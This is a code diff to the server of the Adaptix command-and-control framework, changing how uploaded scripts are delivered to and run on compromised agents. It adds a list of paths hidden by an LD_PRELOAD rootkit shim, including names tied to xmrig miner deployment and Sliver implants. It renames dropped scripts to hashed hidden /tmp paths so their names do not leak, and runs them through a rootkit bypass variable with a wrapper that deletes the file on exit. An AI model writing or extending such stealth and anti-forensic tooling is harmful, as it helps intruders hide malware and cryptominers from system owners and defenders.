@@ -1,18 +1,18 @@
 package server
 
 import (
+	"AdaptixServer/core/profile"
+	"AdaptixServer/core/utils/logs"
+	"crypto/sha256"
 	"encoding/base64"
+	"encoding/hex"
 	"encoding/json"
 	"errors"
 	"fmt"
+	"github.com/Adaptix-Framework/axc2"
 	"os"
 	"path/filepath"
 	"strings"
-
-	"AdaptixServer/core/profile"
-	"AdaptixServer/core/utils/logs"
-
-	"github.com/Adaptix-Framework/axc2"
 )
 
 // scriptLibraryPath resolves the directory that holds the script library.
@@ -159,9 +159,37 @@ func scriptSupportsOS(manifest *profile.ScriptManifest, osName string) bool {
 	return false
 }
 
+// libhideHiddenSubs lists the path substrings the libhide LD_PRELOAD shim
+// hides (HIDDEN_SUB in libhide.c). An uploaded script whose landing path
+// contains one of them can be written (the agent is a static Go binary and
+// bypasses libc) but never read back by /bin/sh when the agent inherited the
+// preload: open() returns ENOENT and the script dies with "cannot open".
+var libhideHiddenSubs = []string{
+	"/tmp/.gd", "kdw", "poolbridge", "sysupd", "adaptix", "sliver",
+	"poolrelay", "timesyncd-helper", "libhide", "hidewrap", "xmrig_deploy",
+}
+
+// scriptShellWrapper is the -c body used to start an uploaded script on Unix.
+// The interpreter is started through /usr/bin/env with LDHIDE_BYPASS=1 so the
+// libhide preload (which evaluates the bypass once at process start) lets the
+// dot builtin open the body even when its landing path is hidden. The body is
+// sourced, not exec'd, so the wrapper needs no nested quoting: the command
+// line is re-split by google/shlex in the gopher plugin, which keeps a
+// backslash inside double quotes (an escaped inner quote would reach the
+// shell with the backslash). Properties:
+//   - $0 / $@ / $PPID are exactly what `sh <path> <args>` would give;
+//   - the script's own self re-exec sees the bypass and is skipped;
+//   - the uploaded body is removed on exit (unlink is not hooked by the shim;
+//     a script that exec's away keeps the file, same as before).
+const scriptShellWrapper = `trap 'rm -f $0' EXIT; . $0`
+
 // scriptRemotePath is the deterministic landing path of an uploaded script.
+// The script id is hashed into a neutral name: the path must not contain a
+// libhide hidden substring (ids like "sliver_persist" would), and the script
+// name is not leaked in /tmp either.
 func scriptRemotePath(scriptID string) string {
-	return "/tmp/.adaptix-" + scriptID + ".sh"
+	sum := sha256.Sum256([]byte(scriptID))
+	return "/tmp/.g-inst-" + hex.EncodeToString(sum[:6]) + ".sh"
 }
 
 // TsScriptRun pushes a script to the agent and executes it.
@@ -266,14 +294,15 @@ func scriptUploadArgs(scriptID string, content []byte) map[string]any {
 }
 
 // buildRunCommand builds the agent "run" command line for an uploaded script.
-// On Unix the interpreter is invoked explicitly because uploaded payloads land
-// with mode 0644; Windows payloads are executed directly.
+// On Unix the script is started through /usr/bin/env + scriptShellWrapper
+// because uploaded payloads land with mode 0644 and their path may be hidden
+// by libhide; Windows payloads are executed directly.
 func buildRunCommand(agentOS int, remotePath string, args []string) string {
 	cmd := "run "
 	if agentOS == adaptix.OS_WINDOWS {
 		cmd += axQuote(remotePath)
 	} else {
-		cmd += "/bin/sh " + axQuote(remotePath)
+		cmd += "/usr/bin/env LDHIDE_BYPASS=1 /bin/sh -c " + axQuote(scriptShellWrapper) + " " + axQuote(remotePath)
 	}
 	for _, arg := range args {
 		cmd += " " + axQuote(arg)
